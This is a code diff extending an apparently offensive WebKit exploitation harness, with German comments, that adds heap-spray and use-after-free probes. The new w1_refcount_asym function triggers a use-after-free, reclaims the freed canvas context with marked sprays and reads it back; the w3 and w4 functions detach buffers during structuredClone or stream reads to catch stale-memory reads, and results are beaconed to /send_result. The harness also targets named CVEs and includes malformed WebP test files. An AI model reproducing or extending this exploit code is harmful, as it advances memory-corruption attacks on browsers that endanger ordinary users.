@@ -5030,7 +5030,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
 // oder Shell: {"fn":"kl_canary_arm_name","args":["name","bug_262616"]}
 (function(){
   if (window.KLCANARY) return;
-  var NAMES = ["bug_262616", "bug_263794", "cve_2023_42950", "cve_2024_23213", "svg_smil_removal", "css_transition_reentrancy", "rab_transfer_race", "waapi_reentrancy", "svguse_filter_refs", "range_selection_exec", "msgport_transfer", "observer_reentrancy", "array_proxy_species", "xslt_processor", "named_properties", "waapi_target_removal", "svguse_href_layout", "range_selection_reentrant", "dsh_aliasing", "grad_uaf", "method_uaf", "ab_class", "waapi_deep", "svg_deep", "xslt_deep", "css_parser", "regexp_yarr", "intl_icu", "history_state", "error_stack", "blob_reader", "proxy_reflect", "history_clones", "two_uaf", "xml_lxgrow", "tzone_location", "error_instance", "fontface_status", "cve_40447", "motosquid_arw", "ab_vs_webcore", "moto_free_check", "paint_uaf", "worker_font_uaf", "worker_font_uaf_carrier", "marker_rip_oracle", "w2_pattern_resize", "e4_read_control", "v25071", "style_builder_reent", "moto_webcore", "weakptr_write", "weakptr_sweep", "shadow_font_then", "gc_races", "fillstyle_canary", "fillstyle_min", "fillstyle_size", "imagedata_residual", "path2d_reclaim", "state_corrupt", "wrapper_teardown", "neighbor_oob", "header_desync", "stringimpl_read", "backing_fields", "native_reclaim", "backing_fields_deep", "byte_read_channel", "worker_teardown", "webcore_same_heap_spray", "stale_view_iframe", "multioffset_scan", "state_corrupt_control", "serializer_reentrancy_uaf", "state_corrupt_v2", "v25007", "v25008", "v25009", "v25010", "v25011", "v25012", "v25013", "v25014", "v25015", "v25016", "v25017"];
+  var NAMES = ["bug_262616", "bug_263794", "cve_2023_42950", "cve_2024_23213", "svg_smil_removal", "css_transition_reentrancy", "rab_transfer_race", "waapi_reentrancy", "svguse_filter_refs", "range_selection_exec", "msgport_transfer", "observer_reentrancy", "array_proxy_species", "xslt_processor", "named_properties", "waapi_target_removal", "svguse_href_layout", "range_selection_reentrant", "dsh_aliasing", "grad_uaf", "method_uaf", "ab_class", "waapi_deep", "svg_deep", "xslt_deep", "css_parser", "regexp_yarr", "intl_icu", "history_state", "error_stack", "blob_reader", "proxy_reflect", "history_clones", "two_uaf", "xml_lxgrow", "tzone_location", "error_instance", "fontface_status", "cve_40447", "motosquid_arw", "ab_vs_webcore", "moto_free_check", "paint_uaf", "worker_font_uaf", "worker_font_uaf_carrier", "marker_rip_oracle", "w2_pattern_resize", "e4_read_control", "v25071", "style_builder_reent", "moto_webcore", "weakptr_write", "weakptr_sweep", "shadow_font_then", "gc_races", "fillstyle_canary", "fillstyle_min", "fillstyle_size", "imagedata_residual", "path2d_reclaim", "state_corrupt", "wrapper_teardown", "neighbor_oob", "header_desync", "stringimpl_read", "backing_fields", "native_reclaim", "backing_fields_deep", "byte_read_channel", "worker_teardown", "webcore_same_heap_spray", "stale_view_iframe", "multioffset_scan", "state_corrupt_control", "serializer_reentrancy_uaf", "state_corrupt_v2", "v25007", "v25008", "v25009", "v25010", "v25011", "v25012", "v25013", "v25014", "v25015", "v25016", "v25017", "w1_refcount_asym", "v25078", "v25077", "w5_finalizer_window", "w5_idle_finalizer", "w5_fr_matrix", "w3_serializer_detach", "w4_byob_detach"];
 
   function beacon(msg){
     try { navigator.sendBeacon("/send_result", msg); } catch(_) {}
@@ -6552,6 +6552,97 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     } finally { try { KL_V9_FIX.reset(); } catch(_){} bag.length = 0; }
   }
 
+  // --- w1_refcount_asym: Overlap halten, Alias-Wrapper per GC zerstoeren, Owner weiter benutzen ---
+  // Idee (W1): alias und owner sind zwei JS-Wrapper um dieselbe Native-Adresse (Reclaim nach UAF).
+  // Der Alias-Wrapper hat sein Objekt schon einmal "besessen" - sein Finalizer unref't die NEUE
+  // Allokation. Faellt sein Wrapper, sinkt der Refcount des Owners -> vorzeitiges Free -> Reclaim
+  // durch das zweite Spray. Ehrlich: fin=0 oder kein SPRAY-HIT heisst nur "nicht beobachtet".
+  function tW1(){
+    if (!window.KL_V9_FIX || typeof window.KL_V9_FIX.triggerUAF !== "function") return "no KL_V9_FIX";
+    if (!document.createElement || typeof WeakRef !== "function" || typeof FinalizationRegistry !== "function") return "no DOM/WeakRef/FinReg";
+    var bag = [], out = [], asyncArmed = false;
+    var MB = 40000 + ((Date.now() % 1000) * 10);
+    var N = 20;
+    function step(n, fn){ try { if (window.KLT) window.KLT.stage("w1:" + n); } catch(_){} kfStage("w1.step", { n: n }); try { out.push(n + ":" + String(fn()).slice(0, 60)); } catch(e) { out.push(n + "=ERR:" + (e && e.name)); } }
+    try {
+      KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF();
+      var alias = window.alias; if (!alias) return "no alias " + out.join(" ");
+      bag.push(alias);
+      var spray = [];
+      for (var si = 0; si < N; si++) {
+        var c = document.createElement("canvas"); c.width = 8; c.height = 8;
+        var x = c.getContext("2d");
+        if (x) { try { x.lineWidth = MB + si; x.miterLimit = MB + si; x.globalAlpha = (MB + si) / 100000; } catch(_){} spray.push({ c: c, x: x }); bag.push(x, c); }
+      }
+      step("sprayed", function(){ return spray.length + " base=" + MB; });
+      var lw = null, ml = null, ga = null;
+      try { lw = alias.lineWidth; } catch(_){}
+      try { ml = alias.miterLimit; } catch(_){}
+      try { ga = alias.globalAlpha; } catch(_){}
+      var idx = -1, reason = "no-match";
+      if (typeof lw === "number" && typeof ml === "number" && typeof ga === "number") {
+        var a = Math.round(lw - MB), b = Math.round(ml - MB), g = Math.round(ga * 100000 - MB);
+        if (Math.floor(lw) === lw && Math.floor(ml) === ml && Math.abs(a - b) < 0.001 && Math.abs(a - g) < 0.001 && a >= 0 && a < N) { idx = a; reason = "three-fields-agree"; }
+        else reason = "inconsistent a=" + a + " b=" + b + " g=" + g;
+      }
+      step("reclaim", function(){ return "idx=" + idx + " (" + reason + ")"; });
+      if (idx < 0) return out.join(" ") + " FAIL-no-exact-idx";
+      var owner = spray[idx].x;
+      step("owner-check", function(){ return "lw=" + owner.lineWidth + " ml=" + owner.miterLimit; });
+      // Refcount-Hypothese: das Canvas-Element haelt den Context mit. Erst wenn beide Halter
+      // (Element + Wrapper) weg sind, kann der Alias-Unref den Refcount auf 0 druecken.
+      // WeakRef auf das Element beweist, ob es wirklich eingesammelt wird.
+      var ownerCv = spray[idx].c, ownerCvWr = new WeakRef(ownerCv);
+      step("drop-elems", function(){ for (var di = 0; di < spray.length; di++) { try { spray[di].c = null; } catch(_){} } ownerCv = null; return "dropped " + spray.length; });
+      // Alias-Wrapper nur noch schwach beobachten und fallen lassen
+      var aliasWr = new WeakRef(alias), fin = 0;
+      var fr = new FinalizationRegistry(function(){ fin++; });
+      try { fr.register(alias, "alias"); } catch(_){}
+      alias = null; try { window.alias = null; } catch(_){}
+      try { window.victim = null; } catch(_){}   // triggerUAF kann victim auf denselben Wrapper setzen - sonst bleibt er am Leben
+      bag.length = 0;
+      // GC-Druck (bounded): grosse ABs + structuredClone + RAB-Resize
+      function pressure(){
+        var keep = [];
+        try { for (var pi = 0; pi < 8; pi++) { var ab = new ArrayBuffer(1048576); new Uint8Array(ab)[0] = pi; keep.push(ab); } } catch(_){}
+        try { if (typeof structuredClone === "function") { var o = { a: new Array(4096).fill(1.5), s: new Array(4097).join("x") }; keep.push(structuredClone(o)); } } catch(_){}
+        try { var rab = new ArrayBuffer(1024, { maxByteLength: 1048576 }); rab.resize(524288); rab.resize(1024); keep.push(rab); } catch(_){}
+        keep.length = 0;
+      }
+      // GC laeuft in WebKit zwischen Task-Turns - Druck synchron im selben Turn sammelt den
+      // Wrapper nicht ein (gemessen 2026-12-21: aliasWrAlive=1 fin=0). Also Ticks per Timer,
+      // Ergebnis kommt als eigener Beacon nach dem CANARY-AFTER.
+      var ticks = 0, series = [];
+      function w1Tick(){
+        ticks++;
+        pressure();
+        var alive = aliasWr.deref() ? 1 : 0;
+        series.push("t" + ticks + ":alive=" + alive + ":fin=" + fin);
+        try { navigator.sendBeacon("/send_result", "[CANARY-W1] t" + ticks + " aliasAlive=" + alive + " fin=" + fin); } catch(_){}
+        if (ticks < 6) { setTimeout(w1Tick, 1500); return; }
+        // Reclaim-Orakel: ist der Owner durch den Alias-Finalizer freigegeben, landet ein Spray auf ihm.
+        // Interleaved allokieren -> Owner lesen, sonst verfehlt ein einzelner Block den Slot.
+        var MRK = 50000 + (Date.now() % 97), hit = null, keep2 = [], reads = [];
+        for (var ri = 0; ri < 400; ri++) {
+          var c2 = document.createElement("canvas"); c2.width = 8; c2.height = 8;
+          var x2 = c2.getContext("2d");
+          if (x2) { try { x2.lineWidth = MRK + ri; x2.miterLimit = MRK + ri; x2.globalAlpha = (MRK + ri) / 100000; } catch(_){} keep2.push(c2, x2); }
+          var v2 = null; try { v2 = owner.lineWidth; } catch(e) { v2 = "ERR:" + (e && e.name); }
+          if (ri % 25 === 0 || typeof v2 === "string") reads.push(v2);
+          if (typeof v2 === "number" && v2 >= MRK && v2 < MRK + 400) { hit = "ri=" + ri + " v=" + v2; break; }
+        }
+        var v = null; try { v = owner.lineWidth; } catch(e) { v = "ERR:" + (e && e.name); }
+        var hitFlag = !!hit;
+        try { navigator.sendBeacon("/send_result", "[CANARY-W1] final aliasAlive=" + (aliasWr.deref() ? 1 : 0) + " canvasAlive=" + (ownerCvWr.deref() ? 1 : 0) + " fin=" + fin + " postUse=" + v + (hitFlag ? " SPRAY-HIT " + hit : " still-own") + " respray=" + keep2.length / 2 + " reads=" + reads.slice(0, 12).join(",") + " series=" + series.join(" ")); } catch(_){}
+        try { KL_V9_FIX.reset(); } catch(_){}
+      }
+      setTimeout(w1Tick, 1000);
+      asyncArmed = true;                       // Zustand bis zum letzten Tick halten, sonst ist das Orakel wertlos
+      out.push("async-armed");
+      return out.join(" ");
+    } finally { if (!asyncArmed) { try { KL_V9_FIX.reset(); } catch(_){} } }
+  }
+
   // --- v25007: Legacy-DOM-Mutation-Event-Praesenz (entscheidet die V25007-Familie) ---
   // rev013/1405-Pack: Reentrancy-UAFs ueber DOM Mutation Events. Wenn auf 14.22
   // kein Event feuert, ist die Familie inert. Hier nur Praesenz + welche Typen feuern.
@@ -6813,6 +6904,238 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     return out.join(" ");
   }
 
+  // --- v25078: fontranges-range-validate - wird unicodeRange auf 14.22 konsultiert? ---
+  // Trigger aus rev014: FontFace mit unicodeRange -> document.fonts.add -> ctx.font -> measureText.
+  // In-range ('A', U+0041 liegt im Range) vs out-of-range ('B') muessen verschiedene Breiten
+  // liefern, wenn die Range konsultiert wird. Kontrolle: Face ohne unicodeRange misst beide gleich.
+  // Ergebnis kommt zweimal: synchron und (nach Font-Aufloesung) als eigenes Beacon.
+  function tV25078(){
+    if (typeof FontFace !== "function" || !document.fonts || typeof document.fonts.add !== "function") return "no FontFaceSet";
+    if (!document.createElement) return "no DOM";
+    var out = [], fam = "frv" + Date.now().toString(36);
+    var cv = document.createElement("canvas"); cv.width = 64; cv.height = 8;
+    var cx = cv.getContext("2d");
+    var fAll = null, fA = null;
+    function wid(txt){ try { return cx.measureText(txt).width; } catch(e) { return "ERR:" + (e && e.name); } }
+    function pair(tag){
+      var a = wid("A"), b = wid("B"), c = wid("ABABAB");
+      out.push(tag + ":A=" + a + " B=" + b + " AB=" + c);
+      return { A: a, B: b };
+    }
+    function consultedOf(w){ return (typeof w.A === "number" && typeof w.B === "number" && Math.abs(w.A - w.B) > 0.01) ? 1 : 0; }
+    // Belastbarer als Breiten-Vergleich zweier VERSCHIEDENER Zeichen: load(font, text)
+    // liefert die Menge passender Faces - unicodeRange entscheidet laut Spec mit.
+    var loadDone = 0, loadRes = {};
+    function loadProbe(tag, fontName, txt){
+      try { document.fonts.load("10px " + fontName, txt).then(function(list){
+        loadRes[tag] = list ? list.length : "?";
+      }, function(){ loadRes[tag] = "rej"; }).then(function(){
+        loadDone++;
+        if (loadDone < 4) return;
+        try { navigator.sendBeacon("/send_result", "[CANARY-V25078] load A/ranged=" + loadRes.A_ranged + " B/ranged=" + loadRes.B_ranged + " A/noRange=" + loadRes.A_plain + " B/noRange=" + loadRes.B_plain + " | " + out.join(" | ")); } catch(_){}
+      }); } catch(_) { loadRes[tag] = "throw"; }
+    }
+    try {
+      fAll = new FontFace(fam + "_all", 'local("Arial")');
+      fA = new FontFace(fam + "_A", 'local("Arial")', { unicodeRange: "U+0041" });
+      try { document.fonts.add(fAll); document.fonts.add(fA); } catch(_){}
+      cx.font = "10px " + fam + "_all"; var w0 = pair("noRange");
+      cx.font = "10px " + fam + "_A";   var w1 = pair("rangeA");
+      out.push("consulted-sync=" + consultedOf(w1));
+      loadProbe("A_ranged", fam + "_A", "A");
+      loadProbe("B_ranged", fam + "_A", "B");
+      loadProbe("A_plain", fam + "_all", "A");
+      loadProbe("B_plain", fam + "_all", "B");
+      try {
+        document.fonts.load("10px " + fam + "_A", "AB").then(function(){
+          cx.font = "10px " + fam + "_A"; var w2 = pair("rangeA-loaded");
+          var c2 = consultedOf(w2), c0 = consultedOf(w0);
+          try { navigator.sendBeacon("/send_result", "[CANARY-V25078] " + out.join(" | ") + " consulted-loaded=" + c2 + " consulted-noRange=" + c0); } catch(_){}
+          try { document.fonts.delete(fAll); document.fonts.delete(fA); } catch(_){}
+        });
+      } catch(_){}
+      return out.join(" | ");
+    } catch(e) {
+      try { if (fAll) document.fonts.delete(fAll); if (fA) document.fonts.delete(fA); } catch(_){}
+      return "ERR:" + (e && e.name) + " " + out.join(" | ");
+    }
+  }
+
+  // --- v25077: fontranges-cycle-20 - Range-Validierung im Zyklus (rev014) ---
+  // 5 Contexts x 20 Zyklen: ctx.font abwechselnd auf Range-Face / Kontroll-Face setzen,
+  // measureText, Beacon vor/nach JEDEM Aufruf. Frischer WebProcess empfohlen (ein Lauf = ein Boot).
+  // Ziel: fired>0 mit Width-Anomalie oder Seiten-Tod -> Range-Validierung laeuft ueber den Rehash-Pfad.
+  function tV25077(){
+    if (typeof FontFace !== "function" || !document.fonts || !document.createElement) return "no FontFaceSet";
+    var fam = "frcy" + Date.now().toString(36);
+    var faces = [], ctxs = [], beacons = 0;
+    function b(tag){ beacons++; try { navigator.sendBeacon("/send_result", "[V25077] " + tag); } catch(_){} }
+    try {
+      var fA = new FontFace(fam + "_A", 'local("Arial")', { unicodeRange: "U+0041" });
+      var fAll = new FontFace(fam + "_all", 'local("Arial")');
+      try { document.fonts.add(fA); document.fonts.add(fAll); } catch(_){}
+      faces.push(fA, fAll);
+      for (var i = 0; i < 5; i++) { var cv = document.createElement("canvas"); cv.width = 32; cv.height = 8; ctxs.push(cv.getContext("2d")); }
+      var text = "AABBA", widths = [];
+      for (var cyc = 0; cyc < 20; cyc++) {
+        for (var k = 0; k < ctxs.length; k++) {
+          var cx = ctxs[k];
+          try { cx.font = "10px " + fam + ((cyc % 2) ? "_A" : "_all"); } catch(_){}
+          b("pre c" + cyc + "/" + k);
+          var w = -1; try { w = cx.measureText(text).width; } catch(e) { w = "ERR:" + (e && e.name); }
+          b("post c" + cyc + "/" + k + " w=" + w);
+          widths.push(w);
+        }
+      }
+      var uniq = {}; for (var u = 0; u < widths.length; u++) uniq[widths[u]] = (uniq[widths[u]] || 0) + 1;
+      var keys = Object.keys(uniq);
+      return "cycles=20 ctxs=5 beacons=" + beacons + " distinctWidths=" + keys.length + " (" + keys.slice(0, 6).map(function(x){ return x + "x" + uniq[x]; }).join(",") + ")";
+    } catch(e) { return "ERR:" + (e && e.name) + " beacons=" + beacons; }
+    finally { for (var d = 0; d < faces.length; d++) { try { document.fonts.delete(faces[d]); } catch(_){} } }
+  }
+
+  // --- w5_finalizer_window: feuert FinalizationRegistry auf 14.22 ueberhaupt, und wann? ---
+  // Ein FontFace + WeakRef + FinReg loslassen, dann 20 Ticks a 2 s: WeakRef alive? fin-Zaehler?
+  // Offene Frage von heute: bei W1 wurde der Wrapper eingesammelt, aber fin blieb 0 - Fenster zu kurz?
+  function tW5(cfg){
+    if (typeof FontFace !== "function" || typeof WeakRef !== "function" || typeof FinalizationRegistry !== "function") return "no FontFace/WeakRef/FinReg";
+    var idle = !!(cfg && cfg.idle), MAX = idle ? 60 : 20;
+    var fin = 0, finCtl = 0, wr = null, ticks = 0, series = [];
+    var fr = new FinalizationRegistry(function(){ fin++; });
+    var frC = new FinalizationRegistry(function(){ finCtl++; });
+    try { (function(){ var ctl = {}; frC.register(ctl, "ctl"); ctl = null; })(); } catch(_){}
+    try { var wf = new FontFace("w5f" + Date.now().toString(36), 'local("Arial")'); wr = new WeakRef(wf); fr.register(wf, "w5"); wf = null; } catch(e) { return "ERR:" + (e && e.name); }
+    try { window.__w5frs = [fr, frC]; } catch(_){}   // FRs halten - sonst wird der Callback nie zugestellt (W5M-Befund)
+    function pressure(){ var keep = []; try { for (var pi = 0; pi < 4; pi++) keep.push(new ArrayBuffer(1048576)); } catch(_){} keep.length = 0; }
+    function tick(){
+      ticks++; if (!idle) pressure();
+      var alive = wr.deref() ? 1 : 0;
+      series.push("t" + ticks + ":a" + alive + ":f" + fin + ":c" + finCtl);
+      try { navigator.sendBeacon("/send_result", "[CANARY-W5] t" + ticks + " alive=" + alive + " fin=" + fin + " finCtl=" + finCtl + (idle ? " idle" : "")); } catch(_){}
+      if (ticks < MAX) { setTimeout(tick, 2000); return; }
+      try { navigator.sendBeacon("/send_result", "[CANARY-W5] final " + (idle ? "idle " : "") + "setSize=" + (function(){ try { return document.fonts ? document.fonts.size : -1; } catch(_) { return "err"; } })() + " series=" + series.join(" ")); } catch(_){}
+    }
+    setTimeout(tick, 2000);
+    return "armed " + MAX + "x2s" + (idle ? " idle" : "");
+  }
+
+  // --- w3_serializer_detach: Buffer mitten in der Serialisierung detachen, dann Reclaim lesen ---
+  // W3-Idee: structuredClone laeuft ueber den Objekt-Graph; ein Getter detacht einen ArrayBuffer,
+  // der weiter unten als TypedArray im selben Graphen haengt, und spuelt Reclaim-Bloecke nach.
+  // Liest der Serializer danach die freigegebene Backing, erscheint das Spray (0xAA) im Klon.
+  // Kontrolle: derselbe Graph ohne Detach muss 0x11 liefern.
+  function tW3(){
+    if (typeof structuredClone !== "function") return "no structuredClone";
+    var out = [], SIZE = 0x1000, MARK = 0xAA;
+    function run(detach) {
+      var ab = new ArrayBuffer(SIZE), ta = new Uint8Array(ab);
+      for (var i = 0; i < ta.length; i++) ta[i] = 0x11;
+      var msg = {}, detachErr = null, sprayed = 0;
+      Object.defineProperty(msg, "g", { enumerable: true, get: function(){
+        if (!detach) return 1;
+        try { window.postMessage("detach-ping", "*", [ab]); } catch(e) { detachErr = (e && e.name) || String(e); return 1; }
+        var keep = [];
+        for (var k = 0; k < 8; k++) { var nb = new ArrayBuffer(SIZE); var nv = new Uint8Array(nb); for (var j = 0; j < nv.length; j++) nv[j] = MARK; keep.push(nb); }
+        window.__w3keep = (window.__w3keep || []).concat(keep); sprayed = keep.length;
+        return 1;
+      }});
+      msg.ta = ta;
+      var cloned = null, err = null;
+      try { cloned = structuredClone(msg); } catch(e) { err = (e && e.name) || String(e); }
+      var lenAfter = -1; try { lenAfter = ta.byteLength; } catch(_) {}
+      var first = null, allMark = null, all11 = null;
+      if (cloned && cloned.ta) {
+        first = cloned.ta[0]; allMark = true; all11 = true;
+        for (var q = 0; q < cloned.ta.length; q++) { if (cloned.ta[q] !== MARK) allMark = false; if (cloned.ta[q] !== 0x11) all11 = false; if (!allMark && !all11) break; }
+      }
+      out.push("detach=" + detach + " err=" + err + " detachErr=" + detachErr + " sprayed=" + sprayed + " taLenAfter=" + lenAfter + " cloneFirst=" + first + " allMark=" + allMark + " all11=" + all11);
+    }
+    try { run(false); run(true); } catch(e) { out.push("ERR:" + (e && e.name)); }
+    return out.join(" | ");
+  }
+
+  // --- w4_byob_detach: BYOB-Read-View detachen, dann Daten in den Stream schieben ---
+  // W4-Idee: reader.read(view) haelt die View; wird ihr ArrayBuffer vor der Erfuellung
+  // detached, darf die Stream-Fuellung nicht mehr in die alte Backing schreiben.
+  // Orakel: Reclaim-Spray (0xAA) direkt nach dem Detach - taucht dort die Stream-Farbe
+  // (0x55) auf oder bleibt sie unberuehrt? Zusaetzlich resLen/first der gelieferten View.
+  function tW4(){
+    if (typeof ReadableStream !== "function") return "no ReadableStream";
+    var out = [], SIZE = 0x100, MARK = 0xAA, SRC = 0x55, done = 0;
+    function finish(){
+      done++;
+      try { navigator.sendBeacon("/send_result", "[CANARY-W4] settled=" + done + ": " + out.join(" | ")); } catch(_){}
+    }
+    function run(detach){
+      var ab = new ArrayBuffer(SIZE), view = new Uint8Array(ab);
+      for (var i = 0; i < view.length; i++) view[i] = 0x11;
+      var ctrl = null, err = null, keep = [], rs = null, reader = null, p = null;
+      try { rs = new ReadableStream({ type: "bytes", pull: function(c){ ctrl = c; } }, { highWaterMark: 0 }); } catch(e) { err = "stream:" + (e && e.name); }
+      try { if (rs) reader = rs.getReader({ mode: "byob" }); } catch(e) { err = (err || "") + " reader:" + (e && e.name); }
+      try { if (reader) p = reader.read(view); } catch(e) { err = (err || "") + " read:" + (e && e.name); }
+      if (!p) { out.push("detach=" + detach + " setup-failed err=" + err); finish(); return; }
+      var tries = 0;
+      function go(){
+        // pull() laeuft erst im Microtask - begrenzt auf den Controller warten
+        if (!ctrl && tries++ < 20) { setTimeout(go, 50); return; }
+        if (detach) {
+          try { window.postMessage("w4-ping", "*", [ab]); } catch(e) { err = "detach:" + (e && e.name); }
+          for (var k = 0; k < 8; k++) { var nb = new ArrayBuffer(SIZE); var nv = new Uint8Array(nb); for (var j = 0; j < nv.length; j++) nv[j] = MARK; keep.push(nv); }
+        }
+        try {
+          var src = new Uint8Array(SIZE); for (var q = 0; q < src.length; q++) src[q] = SRC;
+          if (ctrl) ctrl.enqueue(src); else err = (err || "") + " no-ctrl";
+        } catch(e) { err = (err || "") + " enq:" + (e && e.name); }
+        p.then(function(r){
+          var v = r && r.value, len = v ? v.byteLength : -1, f = (v && v.length) ? v[0] : null;
+          var hit = -1; for (var h = 0; h < keep.length; h++) { if (keep[h][0] !== MARK) { hit = h; break; } }
+          out.push("detach=" + detach + " err=" + err + " resLen=" + len + " first=" + f + " sprayHit=" + hit);
+          finish();
+        }, function(e){
+          out.push("detach=" + detach + " err=" + err + " rejected=" + (e && e.name));
+          finish();
+        });
+      }
+      go();
+    }
+    try { run(false); run(true); } catch(e) { out.push("ERR:" + (e && e.name)); }
+    // Diagnose: auch bei haengenden Promises muss der Zustand (inkl. err) sichtbar werden
+    setTimeout(function(){ try { navigator.sendBeacon("/send_result", "[CANARY-W4] timeout settled=" + done + " out=" + out.join(" | ")); } catch(_){} }, 5000);
+    return "armed";
+  }
+
+  // --- w5_fr_matrix: fuer welche Target-Arten wird der FR-Callback bedient? ---
+  // Matrix: {} (Kontrolle), detached Element, FontFace, {} mit FontFace-Property.
+  // Jedes Target bekommt WeakRef + eigenes FR; alle starken Refs fallen; 60 Ticks a 2 s.
+  function tW5Matrix(){
+    if (typeof FinalizationRegistry !== "function" || typeof WeakRef !== "function") return "no WeakRef/FinReg";
+    var MAX = 40, names = ["plain", "element", "fontface", "plainWithFace"], wrs = {}, fins = {}, frs = [], series = [];
+    function mk(name, factory){
+      fins[name] = 0;
+      var fr = new FinalizationRegistry(function(){ fins[name] = (fins[name] || 0) + 1; });
+      frs.push(fr);   // FR muss leben, sonst wird der Callback nie zugestellt
+      var o = factory();
+      wrs[name] = new WeakRef(o);
+      fr.register(o, name);
+      o = null;
+    }
+    try { mk("plain", function(){ return {}; }); } catch(_){}
+    try { mk("element", function(){ return document.createElement("div"); }); } catch(_){}
+    try { mk("fontface", function(){ return new FontFace("frx" + Date.now().toString(36), 'local("Arial")'); }); } catch(_){}
+    try { mk("plainWithFace", function(){ return { f: new FontFace("fry" + Date.now().toString(36), 'local("Arial")') }; }); } catch(_){}
+    var ticks = 0;
+    function tick(){
+      ticks++;
+      var line = names.map(function(n){ return n + ":a" + (wrs[n] && wrs[n].deref() ? 1 : 0) + ":f" + (fins[n] || 0); }).join(" ");
+      series.push(line);
+      try { navigator.sendBeacon("/send_result", "[CANARY-W5M] t" + ticks + " " + line); } catch(_){}
+      if (ticks < MAX) { setTimeout(tick, 2000); return; }
+      try { navigator.sendBeacon("/send_result", "[CANARY-W5M] final " + series[series.length - 1]); } catch(_){}
+    }
+    setTimeout(tick, 2000);
+    return "armed " + MAX + "x2s";
+  }
+
   // --- marker_rip_oracle: exakter Marker-Reclaim + RIP-Klassifikation aller Reads ---
   // Stufe 1: Spray mit Drei-Feld-Markern (lw/ml/ga, zufaellige Basis) -> exakter idx.
   // Stufe 2: auf dem reclamten Slot alle lesbaren Kanaele lesen und als
@@ -7000,24 +7323,30 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       body = body.concat([65,78,73,77], u32(6), u32(0), u16(0));
       for (var f = 0; f < frames.length; f++) {
         var fr = frames[f];
-        var pay = u24(fr[0]).concat(u24(fr[1]), u24(fr[2]-1), u24(fr[3]-1), u24(fr[4]), [0], fc);
+        var pay = u24(fr[0] >> 1).concat(u24(fr[1] >> 1), u24(fr[2]-1), u24(fr[3]-1), u24(fr[4]), [0], fc);   // ANMF x/y: Spec speichert offset/2
         body = body.concat([65,78,77,70], u32(pay.length), pay);
         if (pay.length & 1) body.push(0);
       }
       return new Uint8Array([82,73,70,70].concat(u32(body.length), body));
     }
+    // Gueltige Container (Pillow/libwebp-geprueft 2026-12-21): 10 laden, 3 sind absichtliche Rejects.
+    // Bitstream-Groesse je FC: FC1=1x1, FC8=8x8, FC16=16x16, FC64=64x64.
+    // Die frueheren 4 load:error-Varianten waren ungueltig (x/y ungeteilt + Bitstream groesser
+    // als Canvas) - das war kein Decoder-Beweis.
     var variants = [
       { name: "control-valid-1x1", data: new Uint8Array(base) },
       { name: "anim-valid-1x1-2f", data: build(1,1,[[0,0,1,1,100],[0,0,1,1,100]], FC1) },
       { name: "anim-valid-64x64-1f", data: build(64,64,[[0,0,64,64,100]], FC64) },
       { name: "rect64-bit1", data: build(64,64,[[0,0,64,64,100]], FC1) },
       { name: "rect16at0-bit64", data: build(64,64,[[0,0,16,16,100]], FC64) },
-      { name: "rect8at56-bit64", data: build(64,64,[[56,56,8,8,100]], FC64) },
+      { name: "rect8at0-bit64", data: build(64,64,[[0,0,8,8,100]], FC64) },
+      { name: "rect8at56-bit8", data: build(64,64,[[56,56,8,8,100]], FC8) },
+      { name: "rect16at0-bit8", data: build(64,64,[[0,0,16,16,100]], FC8) },
       { name: "rect64-bit16", data: build(64,64,[[0,0,64,64,100]], FC16) },
-      { name: "rect64-bit8", data: build(64,64,[[0,0,64,64,100]], FC8) },
-      { name: "rect8at0-bit64", data: build(8,8,[[0,0,8,8,100]], FC64) },
-      { name: "rect8at56-bit16", data: build(64,64,[[56,56,8,8,100]], FC16) },
-      { name: "reject-frame-at-edge", data: build(64,64,[[63,63,8,8,100]], FC8) }
+      { name: "two-frames-second-mismatch", data: build(64,64,[[0,0,64,64,100],[0,0,8,8,100]], FC64) },
+      { name: "reject-frame-at-edge", data: build(64,64,[[62,62,8,8,100]], FC8) },
+      { name: "reject-offsets-FFFE", data: build(64,64,[[0xFFFE,0xFFFE,8,1,100]], FC8) },
+      { name: "reject-bit-over-canvas", data: build(8,8,[[0,0,8,8,100]], FC64) }
     ];
     var vi = 0;
     function next(){
@@ -9391,11 +9720,11 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
                state_corrupt: tStateCorrupt, state_corrupt_control: tStateCorruptControl, state_corrupt_v2: tStateCorruptV2, v25007: tV25007, v25008: tV25008,
                v25009: function(){ return tMutationReent("v25009"); }, v25010: function(){ return tMutationReent("v25010"); },
                v25011: function(){ return tMutationReent("v25011"); }, v25012: function(){ return tMutationReent("v25012"); },
-               v25013: function(){ return tMutationReent("v25013"); }, v25014: tV25014, v25015: tV25015, v25016: tV25016, v25017: tV25017, marker_rip_oracle: tMarkerRipOracle, w2_pattern_resize: tW2PatternResize, e4_read_control: tE4ReadControl, v25071: tV25071, serializer_reentrancy_uaf: tSerializerReentrancy, wrapper_teardown: tWrapperTeardown, neighbor_oob: tNeighborOob,
+               v25013: function(){ return tMutationReent("v25013"); }, v25014: tV25014, v25015: tV25015, v25016: tV25016, v25017: tV25017, v25078: tV25078, v25077: tV25077, w5_finalizer_window: tW5, w5_idle_finalizer: function(){ return tW5({ idle: true }); }, w5_fr_matrix: tW5Matrix, w3_serializer_detach: tW3, w4_byob_detach: tW4, marker_rip_oracle: tMarkerRipOracle, w2_pattern_resize: tW2PatternResize, e4_read_control: tE4ReadControl, v25071: tV25071, serializer_reentrancy_uaf: tSerializerReentrancy, wrapper_teardown: tWrapperTeardown, neighbor_oob: tNeighborOob,
                header_desync: tHeaderDesync, stringimpl_read: tStringimplRead,
                backing_fields: tBackingFields, native_reclaim: tNativeReclaim,
                backing_fields_deep: tBackingDeep, byte_read_channel: tByteRead, worker_teardown: tWorkerTeardown, webcore_same_heap_spray: tSameHeapSpray,
-               stale_view_iframe: tStaleViewIframe, multioffset_scan: tMultiOffset };
+               stale_view_iframe: tStaleViewIframe, multioffset_scan: tMultiOffset, w1_refcount_asym: tW1 };
   // KLF-Instrumentierung: Pass-through-Wrapper, Signatur (name, id) bleibt erhalten
   try { if (window.KLF && window.KLF.instrument) for (var armId in ARMS) ARMS[armId] = window.KLF.instrument("canary." + armId, ARMS[armId]); } catch(_){}
 
@@ -13116,6 +13445,12 @@ function sfScan(bag){
 function sfRun(cfg){
   cfg = cfg || {};
   var perLen = (typeof cfg.perLen === "number" && cfg.perLen > 0) ? cfg.perLen : 4;
